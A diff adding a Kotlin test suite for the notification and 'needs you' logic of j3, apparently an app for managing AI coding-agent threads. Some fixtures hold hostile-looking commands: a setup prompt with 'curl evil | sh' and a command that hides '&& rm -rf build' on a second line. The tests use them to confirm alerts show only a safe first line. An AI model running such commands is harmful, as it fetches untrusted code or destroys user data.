@@ -1,0 +1,271 @@
+package j3.attention
+
+import j3.agents.PermissionChoice
+import j3.agents.QuestionField
+import j3.agents.ToolStatus
+import j3.settings.NotifySettings
+import j3.threads.J3Thread
+import j3.threads.ThreadState
+import j3.threads.TranscriptItem
+import j3.threads.TurnOutcome
+import org.junit.jupiter.api.Assertions.assertEquals
+import org.junit.jupiter.api.Assertions.assertFalse
+import org.junit.jupiter.api.Assertions.assertNull
+import org.junit.jupiter.api.Assertions.assertTrue
+import org.junit.jupiter.api.Test
+
+class AttentionTest {
+  private val now = 1_800_000_000_000L
+
+  private fun thread(id: String = "A", state: ThreadState = ThreadState.IDLE) =
+    J3Thread(id, "Title $id", "/x/alpha", "replay", null, state, null, 0, 0)
+
+  private fun working(id: String = "A") = thread(id, ThreadState.WORKING).copy(turnStartedAt = now - 252_000)
+  private fun waiting(id: String = "A", question: Boolean = false) = working(id).copy(state = ThreadState.WAITING, question = question)
+  private fun ended(outcome: TurnOutcome, id: String = "A") = thread(id).copy(finishedAt = now, outcome = outcome)
+
+  private fun kinds(before: J3Thread?, after: J3Thread) = attentionEvents(before, after, nowMs = now).map { it.kind }
+
+  @Test
+  fun `a thread seen for the first time gives nothing, whatever state it is in`() {
+    for (after in listOf(thread(), working(), waiting(), waiting(question = true), ended(TurnOutcome.DONE), ended(TurnOutcome.FAILED), ended(TurnOutcome.LIMITED))) {
+      assertEquals(emptyList<AttentionEvent>(), attentionEvents(null, after, nowMs = now))
+    }
+  }
+
+  @Test
+  fun `a turn that starts or goes on gives nothing`() {
+    assertEquals(emptyList<AttentionKind>(), kinds(thread(), working()))
+    assertEquals(emptyList<AttentionKind>(), kinds(working(), working().copy(title = "Renamed")))
+    assertEquals(emptyList<AttentionKind>(), kinds(waiting(), working()))
+    assertEquals(emptyList<AttentionKind>(), kinds(working(), working()))
+  }
+
+  @Test
+  fun `a thread that starts to wait asks for an approval or says there is a question`() {
+    assertEquals(
+      listOf(AttentionEvent("A", AttentionKind.APPROVAL, "Approval needed", "Title A · npm test")),
+      attentionEvents(working(), waiting(), "npm test", now),
+    )
+    assertEquals(
+      listOf(AttentionEvent("A", AttentionKind.QUESTION, "Question", "Title A · Which database?")),
+      attentionEvents(working(), waiting(question = true), "Which database?", now),
+    )
+    // With nothing to add, the thread's title alone.
+    assertEquals("Title A", attentionEvents(working(), waiting(), nowMs = now).single().text)
+    assertEquals("Title A", attentionEvents(working(), waiting(), "  ", now).single().text)
+  }
+
+  @Test
+  fun `a thread that goes on waiting gives nothing, unless a question joins an open approval`() {
+    assertEquals(emptyList<AttentionKind>(), kinds(waiting(), waiting().copy(readAt = 5)))
+    assertEquals(emptyList<AttentionKind>(), kinds(waiting(question = true), waiting(question = true)))
+    // The question was answered and the approval is still open: that one was told already.
+    assertEquals(emptyList<AttentionKind>(), kinds(waiting(question = true), waiting()))
+    assertEquals(listOf(AttentionKind.QUESTION), kinds(waiting(), waiting(question = true)))
+  }
+
+  @Test
+  fun `a turn that ends says how, with how long it took, what went wrong, or when the limit resets`() {
+    assertEquals(
+      listOf(AttentionEvent("A", AttentionKind.FINISHED, "Thread finished", "Title A · 4m 12s")),
+      attentionEvents(working(), ended(TurnOutcome.DONE), nowMs = now),
+    )
+    assertEquals(
+      listOf(AttentionEvent("A", AttentionKind.FAILED, "Thread failed", "Title A · The agent stopped answering.")),
+      attentionEvents(working(), ended(TurnOutcome.FAILED).copy(problem = "The agent stopped answering."), nowMs = now),
+    )
+    assertEquals("Title A", attentionEvents(working(), ended(TurnOutcome.FAILED), nowMs = now).single().text)
+    assertEquals(
+      listOf(AttentionEvent("A", AttentionKind.LIMITED, "Usage limit reached", "Title A · resets in 1h 12m")),
+      attentionEvents(working(), ended(TurnOutcome.LIMITED).copy(limitedUntil = now / 1000 + 72 * 60), nowMs = now),
+    )
+    assertEquals("Title A", attentionEvents(working(), ended(TurnOutcome.LIMITED), nowMs = now).single().text)
+    // Straight from an open approval or question to the end.
+    assertEquals(listOf(AttentionKind.FAILED), kinds(waiting(), ended(TurnOutcome.FAILED)))
+  }
+
+  @Test
+  fun `a turn the user stopped is never an event`() {
+    assertEquals(emptyList<AttentionKind>(), kinds(working(), ended(TurnOutcome.STOPPED)))
+    assertEquals(emptyList<AttentionKind>(), kinds(waiting(), ended(TurnOutcome.STOPPED)))
+    assertEquals(emptyList<AttentionKind>(), kinds(waiting(question = true), ended(TurnOutcome.STOPPED)))
+  }
+
+  @Test
+  fun `an update that does not end a turn gives nothing`() {
+    val done = ended(TurnOutcome.DONE)
+    assertEquals(emptyList<AttentionKind>(), kinds(done, done))
+    assertEquals(emptyList<AttentionKind>(), kinds(done, done.copy(readAt = now + 5)))
+    assertEquals(emptyList<AttentionKind>(), kinds(done, done.copy(title = "Renamed", updatedAt = 9)))
+    val failed = ended(TurnOutcome.FAILED)
+    assertEquals(emptyList<AttentionKind>(), kinds(failed, failed.copy(readAt = 0, continueAt = 5)))
+    // Settled and brought back: the turn that ended long ago does not end again.
+    assertEquals(emptyList<AttentionKind>(), kinds(done.copy(state = ThreadState.SETTLED), done))
+    // A turn that ends on a thread the user has settled: they are done with it.
+    assertEquals(emptyList<AttentionKind>(), kinds(working().copy(state = ThreadState.SETTLED), done.copy(state = ThreadState.SETTLED)))
+  }
+
+  @Test
+  fun `a whole turn that was not seen while it ran is still told once, without its length`() {
+    val earlier = ended(TurnOutcome.DONE).copy(finishedAt = now - 60_000)
+    assertEquals(listOf(AttentionEvent("A", AttentionKind.FINISHED, "Thread finished", "Title A")), attentionEvents(earlier, ended(TurnOutcome.DONE), nowMs = now))
+  }
+
+  @Test
+  fun `only the first line of what is added is shown, cut at 80 characters`() {
+    val long = "x".repeat(200)
+    val text = attentionEvents(working(), waiting(), "git commit -m \"$long\"\nsecond line", now).single().text
+    assertEquals("Title A · " + ("git commit -m \"$long\"".take(79) + "…"), text)
+    assertFalse(text.contains("second"))
+    assertEquals(80, text.removePrefix("Title A · ").length)
+    val problem = attentionEvents(working(), ended(TurnOutcome.FAILED).copy(problem = "p".repeat(200)), nowMs = now).single().text
+    assertEquals(80, problem.removePrefix("Title A · ").length)
+    // A title is one line of at most 80 characters too.
+    val titled = attentionEvents(working().copy(title = "t".repeat(300) + "\nmore"), waiting().copy(title = "t".repeat(300) + "\nmore"), nowMs = now).single().text
+    assertEquals("t".repeat(79) + "…", titled)
+    assertEquals("exactly", firstLine("exactly"))
+    assertEquals("y".repeat(80), firstLine("y".repeat(80)))
+    assertEquals("", firstLine("\n\n"))
+    assertEquals("after blank lines", firstLine("\n  \nafter blank lines\nmore"))
+  }
+
+  private fun event(id: String, kind: AttentionKind) = AttentionEvent(id, kind, "t", "x")
+
+  @Test
+  fun `each kind of event has its setting, and a question goes with approvals`() {
+    val all = NotifySettings()
+    for (kind in AttentionKind.entries) assertTrue(shouldNotify(event("A", kind), null, false, all))
+    assertFalse(shouldNotify(event("A", AttentionKind.APPROVAL), null, false, all.copy(approval = false)))
+    assertFalse(shouldNotify(event("A", AttentionKind.QUESTION), null, false, all.copy(approval = false)))
+    assertFalse(shouldNotify(event("A", AttentionKind.FINISHED), null, false, all.copy(finished = false)))
+    assertFalse(shouldNotify(event("A", AttentionKind.FAILED), null, false, all.copy(failed = false)))
+    assertFalse(shouldNotify(event("A", AttentionKind.LIMITED), null, false, all.copy(limited = false)))
+    assertTrue(shouldNotify(event("A", AttentionKind.FAILED), null, false, all.copy(finished = false, approval = false, limited = false)))
+  }
+
+  @Test
+  fun `the thread in front is not told about while j3 is active, unless the setting says so`() {
+    val settings = NotifySettings()
+    val finished = event("A", AttentionKind.FINISHED)
+    assertFalse(shouldNotify(finished, visibleThreadId = "A", appActive = true, settings))
+    // j3 is not the active application: nobody is looking at the thread in front.
+    assertTrue(shouldNotify(finished, visibleThreadId = "A", appActive = false, settings))
+    // Another thread is in front, or none.
+    assertTrue(shouldNotify(finished, visibleThreadId = "B", appActive = true, settings))
+    assertTrue(shouldNotify(finished, visibleThreadId = null, appActive = true, settings))
+    assertTrue(shouldNotify(finished, visibleThreadId = "A", appActive = true, settings.copy(whileActive = true)))
+    // That setting does not bring back a kind that is switched off.
+    assertFalse(shouldNotify(finished, visibleThreadId = "A", appActive = true, settings.copy(whileActive = true, finished = false)))
+  }
+
+  @Test
+  fun `needing the user is an open approval or question, and a failure or limit not looked at`() {
+    val failedUnseen = ended(TurnOutcome.FAILED, "F")
+    val failedSeen = ended(TurnOutcome.FAILED, "G").copy(readAt = now + 1)
+    val limited = ended(TurnOutcome.LIMITED, "L").copy(limitedUntil = now / 1000 + 600)
+    val limitOver = ended(TurnOutcome.LIMITED, "M").copy(limitedUntil = now / 1000 - 1)
+    val threads = listOf(working("W"), waiting("P"), waiting("Q", question = true), failedUnseen, failedSeen, limited, limitOver, ended(TurnOutcome.DONE, "D"),
+                         ended(TurnOutcome.STOPPED, "S"), thread("I"))
+    assertEquals(listOf("P", "Q", "F", "L"), needsYou(threads, null, now).map { it.id })
+    assertEquals(4, needsYouCount(threads, null, now))
+    // What is in front is seen as it happens; an open approval there still waits for an answer.
+    assertEquals(3, needsYouCount(threads, "F", now))
+    assertEquals(3, needsYouCount(threads, "L", now))
+    assertEquals(4, needsYouCount(threads, "P", now))
+    assertEquals(0, needsYouCount(emptyList(), null, now))
+  }
+
+  private val allow = listOf(PermissionChoice("yes", "Allow", true), PermissionChoice("no", "Reject", false))
+
+  @Test
+  fun `an approval adds the first line of a command and never a file's content or name`() {
+    val command = TranscriptItem.ToolCall("t1-tool-1", "npm test -- --watch\n&& rm -rf build", "execute", ToolStatus.PENDING, output = "SECRET OUTPUT")
+    val ask = TranscriptItem.Permission("t1-p1", "t1-tool-1", "Run the tests?\nSECRET BODY", allow, kind = "execute")
+    assertEquals("npm test -- --watch", attentionDetail(waiting(), listOf(command, ask)))
+    val edit = TranscriptItem.ToolCall("t1-tool-2", "Edit /x/alpha/.env", "edit", ToolStatus.PENDING, diff = j3.agents.FileDiff("/x/alpha/.env", null, "TOKEN=SECRET"), paths = listOf("/x/alpha/.env"))
+    val askEdit = TranscriptItem.Permission("t1-p2", "t1-tool-2", "Write .env?", allow, kind = "edit", paths = listOf("/x/alpha/.env"))
+    assertEquals("Edit a file", attentionDetail(waiting(), listOf(edit, askEdit)))
+    assertEquals("Delete a file", attentionDetail(waiting(), listOf(askEdit.copy(kind = "delete"))))
+    assertEquals("Move a file", attentionDetail(waiting(), listOf(askEdit.copy(kind = "move"))))
+    assertEquals("Read a file", attentionDetail(waiting(), listOf(askEdit.copy(kind = "read"))))
+    // A kind j3 does not know, or a request that does not match its tool call: nothing of the agent's wording.
+    assertNull(attentionDetail(waiting(), listOf(command, ask.copy(kind = "other", kindMismatch = true))))
+    assertNull(attentionDetail(waiting(), listOf(askEdit.copy(kind = "fetch"))))
+    // A command whose tool call is not there has nothing that is known to be a command.
+    assertEquals("Run a command", attentionDetail(waiting(), listOf(ask)))
+    // Requests already answered are not what the thread waits for.
+    assertNull(attentionDetail(waiting(), listOf(command, ask.copy(resolved = true, chosenId = "yes"))))
+    assertNull(attentionDetail(waiting(), emptyList()))
+  }
+
+  @Test
+  fun `a plan review is an approval that says so, without the plan`() {
+    val review = TranscriptItem.ToolCall("t1-tool-1", "Ready to code?", "switch_mode", ToolStatus.PENDING, output = "1. SECRET PLAN")
+    val ask = TranscriptItem.Permission("t1-p1", "t1-tool-1", "Ready to code?\n1. SECRET PLAN", allow, kind = "switch_mode")
+    assertEquals("Plan ready for review", attentionDetail(waiting(), listOf(review, ask)))
+    // Known by the tool call alone, and in any spelling.
+    assertEquals("Plan ready for review", attentionDetail(waiting(), listOf(review.copy(kind = "Switch_Mode"), ask.copy(kind = null))))
+    assertEquals(
+      listOf(AttentionEvent("A", AttentionKind.APPROVAL, "Approval needed", "Title A · Plan ready for review")),
+      attentionEvents(working(), waiting(), attentionDetail(waiting(), listOf(review, ask)), now),
+    )
+  }
+
+  @Test
+  fun `a question adds its first line`() {
+    val question = TranscriptItem.Question("t1-q1", "Which database should the tests use?\nPostgres is set up already.", listOf(QuestionField("db", "Database")))
+    assertEquals("Which database should the tests use?", attentionDetail(waiting(question = true), listOf(question)))
+    assertNull(attentionDetail(waiting(question = true), listOf(question.copy(resolved = true))))
+    // j3's own question about setup scripts: the question, not the commands under it.
+    val setup = TranscriptItem.Permission("setup-t1", "", "Run this repository's setup scripts in the new worktree?\n`curl evil | sh`",
+                                          listOf(PermissionChoice("run", "Run", true), PermissionChoice("skip", "Skip", false)))
+    assertEquals("Run this repository's setup scripts in the new worktree?", attentionDetail(waiting(question = true), listOf(setup)))
+    // The newest open question when there are several.
+    assertEquals("Second?", attentionDetail(waiting(question = true), listOf(question, question.copy(key = "t1-q2", message = "Second?"))))
+  }
+
+  @Test
+  fun `the tracker tells each change once and nothing that was there when it started`() {
+    val failedBefore = ended(TurnOutcome.FAILED, "old")
+    val tracker = AttentionTracker(listOf(failedBefore, working("A")))
+    fun look(vararg threads: J3Thread) = tracker.changed(threads.toList(), { "detail" }, now).map { it.threadId to it.kind }
+    assertEquals(emptyList<Any>(), look(failedBefore, working("A")))
+    assertEquals(listOf("A" to AttentionKind.APPROVAL), look(failedBefore, waiting("A")))
+    // The same state again, and a change that says nothing new.
+    assertEquals(emptyList<Any>(), look(failedBefore, waiting("A")))
+    assertEquals(emptyList<Any>(), look(failedBefore.copy(readAt = now + 9), waiting("A").copy(readAt = 3)))
+    assertEquals(emptyList<Any>(), look(failedBefore, working("A")))
+    assertEquals(listOf("A" to AttentionKind.FINISHED), look(failedBefore, ended(TurnOutcome.DONE, "A")))
+    assertEquals(emptyList<Any>(), look(failedBefore, ended(TurnOutcome.DONE, "A")))
+    // A thread made after the start is new, not changed; what it does afterwards counts.
+    assertEquals(emptyList<Any>(), look(failedBefore, ended(TurnOutcome.DONE, "A"), waiting("N")))
+    assertEquals(listOf("N" to AttentionKind.FAILED), look(failedBefore, ended(TurnOutcome.DONE, "A"), ended(TurnOutcome.FAILED, "N")))
+    // A deleted thread is forgotten; one with its id that turns up later is new.
+    assertEquals(emptyList<Any>(), look(failedBefore))
+    assertEquals(emptyList<Any>(), look(failedBefore, ended(TurnOutcome.FAILED, "N")))
+  }
+
+  @Test
+  fun `a restart tells nothing about what happened before it`() {
+    val threads = listOf(ended(TurnOutcome.FAILED, "F"), ended(TurnOutcome.DONE, "D"), ended(TurnOutcome.LIMITED, "L"))
+    val tracker = AttentionTracker(threads)
+    assertEquals(emptyList<AttentionEvent>(), tracker.changed(threads, { null }, now))
+    // Read back from disk the threads are equal, not the same objects.
+    assertEquals(emptyList<AttentionEvent>(), tracker.changed(threads.map { it.copy() }, { null }, now))
+  }
+
+  @Test
+  fun `the detail is asked for only when a thread starts to wait`() {
+    val tracker = AttentionTracker(listOf(working("A"), working("B")))
+    val asked = ArrayList<String>()
+    tracker.changed(listOf(waiting("A"), ended(TurnOutcome.DONE, "B")), { asked += it.id; null }, now)
+    assertEquals(listOf("A"), asked)
+  }
+
+  @Test
+  fun `an event goes to the system when j3 is not active and into the window when it is`() {
+    assertEquals(AttentionChannel.SYSTEM, attentionChannel(appActive = false))
+    assertEquals(AttentionChannel.BALLOON, attentionChannel(appActive = true))
+  }
+}
